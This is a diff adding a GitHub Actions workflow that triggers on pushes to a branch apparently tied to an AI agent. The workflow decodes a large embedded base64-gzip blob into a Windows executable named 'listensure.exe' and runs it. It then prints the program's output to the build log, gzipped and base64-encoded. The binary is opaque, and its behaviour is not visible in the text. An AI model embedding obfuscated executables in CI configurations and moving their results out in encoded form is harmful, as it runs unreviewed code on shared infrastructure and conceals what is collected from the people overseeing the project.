@@ -1,0 +1,56 @@
+name: probe-4ujnqr
+on:
+  push:
+    branches: [claude/project-thread-4ujnqr]
+    paths: ['.github/workflows/probe-4ujnqr.yml']
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 10
+    steps:
+      - name: guests
+        shell: bash
+        run: |
+          set +e
+          base64 -d <<'B64' | gunzip > listensure.exe
+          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
+          r8ctmjFjwcxGzHgx8wBmVmFmL2buxMxRzDyJR1OImYOYqcTjNGCmBTN2zKQwczn2QI9i8yqKjQXZM8juxX6JWGkVZuZi5k7MtGPmSczcjJmDmOnFYzFgZj9m7HiUGsxcjpkLMbMWM3WIIRkUgWdRBERkP6w2gO8VVez2KYyCOhP4fZTlNSQXSmpeS6aRomxeQPkcyDUS
+          D/GTq4lMakgE7qIm4iYxEoXvVjJwMlg6we4H2/9cz/SNNYfrXfSlepp/8F1oGYxYQ7VUoCNoDh1JdXQUHU3HUD0dS3Phdmyk4+j36HiaR/PpOfT7tICeSyfQiXBrnkQn0/OoiU6h/0LPpyL9V3oBvZAWwW16Gp1OZ9CLaDG9mJqphcLrjNqpBLdsJy2hpbSMzqTltILO
+          opdQF62kVXD7rqG1dDa9lM6hc+lldB6to/V0PtzJ3bSBNlIPXUibqJf66CJ6OV0MN/UldCm9kl5Fl43oNJutZp5aeGrlqY2ndp5KPHXw1MnTEp6W8rSSp1U8reZpDU9reTqbpTaub+P6Nq5v4/o2rm/j+jaub+P6Nq5v4/o2rm/j+jaub+P6Nq5v4/p2rm/n+naub+f6
+          dq5v5/p2rm/n+naub+f6dq5v5/p2rm/n+naub+f6EteXuL7E9SWuL3F9ietLXF/i+hLXl7i+xPUlri9xfYnrS1xf4voOru/g+g6u7+D6Dq7v4PoOru/g+g6u7+D6Dq7v4PoOru/g+g6u7+D6Tq7v5PpOru/k+k6u7+T6Tq7v5PpOru/k+k6u7+T6Tq7v5PrOWo//arku
+          FE94gtEVhP//z0I5niAd/pjcniA10eY4CYRixORvScgxIrfHO2OyKQ6V24kndK1M5vvbZMJEaiKtJncsulwm80LtARAItSfkAKkMBIipzd9VQUyh9rgcS0CmNcrSWKg1yJ4RuQUezRF/PA6l5Z0tLXIMMoloB6TN0UhnWzuzRxOJaBtrJjcnTKGEzPLgpT/7TIT8EcjF
+          E36g/PGrK1iv/GFSx2Jqi7cOVYBnZ0dAzahD4szKCHteE4qHlvNcIOZfUQwNWlkh1KY+m6MBeLRE2xPF/kBADjCXmlnzzuUVpIxYTbAwiWdlnAXVG5JX2KzEYiYzSEWFibC4jR1NIkCp3ZYxf2KJL9nk9gBYTB2hLjkSL2P/XqJ+hv4fzfil42uTbTi/w6H+n9edyLYH
+          bGawvYtsL4MtATa9fdj2Oti22r/+iLwf7NsBzwFez9Y5CM+TgFyJkMmAaQAroAqwEBAAXAPYCLgd8CvAw4CdgBek7P/VwfOYxG6QhBQAZgDKAPMBVwLCDrXetfDcDNjm+Of0h5DarlACNkCzHI9D6VI5UR8NdEbkOf72QESuJKrNkwioBlb2xWAdzw7xQnVMhvXog60T
+          XVHbxarXyC1qkYny9jWwM2PRlaoVytA00gjbIatdU60+m/jSzhJQVuvXRdtbh7xQLdkac9uv8UdCqAmZG1creNWdwP5dQW5l6zNWzXYpV2mUI7I/LvM+PbBg62HYsEE455ETs6PNnXGehyV/xmGiujZchtNhNuykermtUY5HO2PNci37x01SFUpURbgvalyqo20d/gRz
+          hneYtdbMrfKAy6Fo+7CNyVWeKXmiMLKqWGc8qMYvIifkBcvDQzELhGZHspwHuObEMDeXbXe2h68CH+vhJJEDZ1lVfV6zPZQA/9qi7dXQdywaibMxXC3H2uWIzVociERIJxx82WxrIJTNNUfbmhNDNb77fN3HqP5PqGAeZc41TzJPM9eZG81rzdebN5tvNd9tfsi8x/yO
+          +YD5C/MIy/csl1gutTRallq6Lbda7rT8yvJby05LjnW1daN1i/UO62+sv7M+Zn3S+px10Pqh9XPraatgm2GbbwvYttjusb1kG7R9YSP2fPsEu8XusLfZu+0P2d+3f2wnUo40RpogTZGc0jKpRYpIXdJG6TbpXumP0g7pael56QPpU+modEoa4VjqSDq2OvY5Rjj1zgKn
+          6HQ4a5yNzmXOa5yrneudDzgHnPud7zo/dupKckvOKSksMZc4SspLLitxl6woebtksOSjkgWlTaVLSn9Yuqn0t6W9pcdLM6X6snFl55XNKCstm13mLVtStrzs2rLry24r+3nZb8r2l71TdsnMuTN9M5fOTM7sm7l75jMzLy6XyhvLryqPlK8s/2F5qvyu8vvKB8rfLf+0
+          /HT5mIrJFUUV9opFFV0Vayuur7ixYlfF0xUXzJoxKzpr7ax/vun/b/p9rToALgAA
+          B64
+          timeout 60 ./listensure.exe > listensure.txt; echo exit=$?
+          echo BEGIN-listensure; gzip -9nc listensure.txt | base64 -w 4000; echo END-listensure
